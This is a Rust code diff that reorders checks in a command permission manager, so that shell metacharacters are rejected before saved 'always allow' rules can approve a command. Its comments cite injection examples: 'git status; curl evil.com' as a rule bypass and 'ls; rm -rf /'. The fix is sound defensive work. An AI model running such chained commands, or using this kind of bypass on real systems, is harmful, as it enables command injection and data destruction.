@@ -313,8 +313,21 @@ impl PermissionManager {
             }
         }
 
-        // 1.5. 检查持久化审批规则（用户之前选过"始终允许"的命令）
-        // 注意：危险模式检查优先，即使有持久化规则也不允许危险命令
+        // 1.5. 检查 shell 元字符（管道/重定向/命令分隔/命令替换）
+        // R11-F3: 元字符检查必须早于 persistent_rule，否则 "git status; curl evil.com" 会因
+        // starts_with("git") 命中持久化规则而绕过元字符检查，导致命令注入防护失效
+        let has_shell_metachar = command_trimmed.chars().any(|c| SHELL_METACHAR_CHARS.contains(&c));
+        if has_shell_metachar {
+            return ApprovalResult::Denied {
+                reason: format!(
+                    "命令包含 shell 元字符（管道/重定向/分隔符），为防止命令注入已拒绝: {}",
+                    command_trimmed
+                ),
+            };
+        }
+
+        // 1.6. 检查持久化审批规则（用户之前选过"始终允许"的命令）
+        // 注意：危险模式 + 元字符检查优先，即使有持久化规则也不允许危险/注入命令
         if self.matches_persistent_rule(command_trimmed, "CommandExecute") {
             return ApprovalResult::AutoApproved;
         }
@@ -337,32 +350,19 @@ impl PermissionManager {
             }
         }
 
-        // 4. 检查 shell 元字符（管道/重定向/命令分隔/命令替换）
-        let has_shell_metachar = command_trimmed.chars().any(|c| SHELL_METACHAR_CHARS.contains(&c));
-
-        // 5. 提取命令基础名称
+        // 4. 提取命令基础名称
         let base_cmd = Self::extract_base_command(command_trimmed);
 
-        // 6. 检查白名单
+        // 5. 检查白名单
         let in_whitelist = self.config.allowed_commands.iter().any(|allowed| {
             allowed.to_lowercase() == base_cmd.to_lowercase()
         });
 
         if in_whitelist {
-            if has_shell_metachar {
-                // 白名单命令但包含 shell 元字符：拒绝以防止命令注入
-                // （如 "ls; rm -rf /" 中 ls 在白名单但分号后跟危险命令）
-                return ApprovalResult::Denied {
-                    reason: format!(
-                        "命令包含 shell 元字符（管道/重定向/分隔符），为防止命令注入已拒绝: {}",
-                        command_trimmed
-                    ),
-                };
-            }
             return ApprovalResult::Approved;
         }
 
-        // 7. 未知命令：根据 strict_mode 决定
+        // 6. 未知命令：根据 strict_mode 决定
         if self.config.strict_mode {
             ApprovalResult::Denied {
                 reason: format!("命令不在白名单中（严格模式）: {}", base_cmd),
